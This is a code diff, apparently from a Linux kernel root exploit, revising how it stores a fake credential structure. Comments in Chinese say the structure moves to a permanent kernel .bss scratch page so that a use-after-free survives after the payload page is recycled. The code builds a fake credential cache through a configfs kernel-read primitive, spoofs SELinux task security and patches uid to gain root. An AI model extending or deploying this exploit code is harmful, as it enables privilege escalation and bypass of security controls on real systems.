@@ -180,10 +180,16 @@ static int gid0_arm_fake_jar(int fd, uint64_t *real_jar_out) {
   syscall(SYS_getcpu, &cpu, NULL, NULL);
   uint64_t poff = 0;
   configfs_read_once(fd, canon_addr(PER_CPU_OFFSET) + cpu * 8, &poff, sizeof(poff));
+  /* ★ 2026-12-02: 假 cred 改放内核 .bss 永久页（hvc3_scratch）。放 payload 页
+   * 时，exploit/relay 退出后页会被 buddy 回收，cred->security 与 cred 本身
+   * 都会指向已复用页（selinux_spoof.h 记录的 put_cred_rcu/symtab_search UAF）。
+   * scratch 拿不到时才退回 payload 页。 */
+  uintptr_t _scr = hvc3_scratch(fd);
+  uintptr_t fobj = _scr ? (_scr + SCR_FOBJ_OFF) : (page_base + 0x2200);
   pr_success("gid0: arm cpu=%u poff=%016llx fcache=%016llx fcpu=%016llx fobj=%016llx\n",
              cpu, (unsigned long long)poff, (unsigned long long)(page_base + 0x2000),
              (unsigned long long)(page_base + 0x2100),
-             (unsigned long long)(page_base + 0x2200));
+             (unsigned long long)fobj);
   uint64_t real_jar = 0;
   if (configfs_read_once(fd, canon_addr(CRED_JAR_SYM), &real_jar, sizeof(real_jar)) !=
       8) {
@@ -191,7 +197,6 @@ static int gid0_arm_fake_jar(int fd, uint64_t *real_jar_out) {
   }
   uintptr_t fcache = page_base + 0x2000;
   uintptr_t fcpu = page_base + 0x2100;
-  uintptr_t fobj = page_base + 0x2200;
   unsigned char cb[0x100];
   memset(cb, 0, sizeof(cb));
   put64(cb, 0x00, (uint64_t)(fcpu - (uintptr_t)poff));
@@ -963,6 +968,16 @@ int try_cfi_stage(void) {
     if (pipe(pw) != 0 || pipe(pg) != 0) {
       pw[0] = pw[1] = pg[0] = pg[1] = -1;
     }
+    /* ★ 2026-12-02: 先认领永久 scratch 页（内核 .bss）再 fork，
+     * 父/子进程都继承 g_pdb_scratch，fake cred 与 tsec 才能落在同一页。 */
+    {
+      uintptr_t scr_pg = hvc3_scratch(fd);
+      pr_info("rootsvc: scratch=%016llx (%s) fobj=%016llx tsec=%016llx\n",
+              (unsigned long long)scr_pg, scr_pg ? "bss" : "payload-UNSAFE",
+              (unsigned long long)(scr_pg ? scr_pg + SCR_FOBJ_OFF : page_base + 0x2200),
+              (unsigned long long)(scr_pg ? scr_pg + SCR_TSEC_OFF : page_base + 0x2400));
+      fsync(1);
+    }
     errno = 0;
     pid_t w = fork();
     int fork_errno = errno;
@@ -990,7 +1005,10 @@ int try_cfi_stage(void) {
           configfs_read_once(fd, canon_addr(CRED_JAR_SYM), &real_jar, sizeof(real_jar));
       uintptr_t fcache = page_base + 0x2000;
       uintptr_t fcpu = page_base + 0x2100;
-      uintptr_t fobj = page_base + 0x2200;
+      /* 与父进程一致：优先用 .bss 永久页里的 fobj（fork 前已认领，
+       * g_pdb_scratch 被继承，这里不会重复探测）。 */
+      uintptr_t _scr_w = hvc3_scratch(fd);
+      uintptr_t fobj = _scr_w ? (_scr_w + SCR_FOBJ_OFF) : (page_base + 0x2200);
       pr_info("fk3: worker=%d poff=%016llx real_jar=%016llx jr=%zd fobj=%016zx\n",
               (int)getpid(), (unsigned long long)poff, (unsigned long long)real_jar, jr,
               fobj);
@@ -2133,7 +2151,8 @@ int try_cfi_stage(void) {
     int patched = 0;
     uint64_t readback_uid = 0xdeadbeef;
     uint64_t orig_sec = 0;
-    uintptr_t fobj_p = page_base + 0x2200;
+    uintptr_t _scr_p = hvc3_scratch(fd);
+    uintptr_t fobj_p = _scr_p ? (_scr_p + SCR_FOBJ_OFF) : (page_base + 0x2200);
     if (rr_ret == (ssize_t)sizeof(rr) && rr.pid > 0) {
       uint64_t real_jar = 0;
       configfs_read_once(fd, canon_addr(CRED_JAR_SYM), &real_jar, sizeof(real_jar));
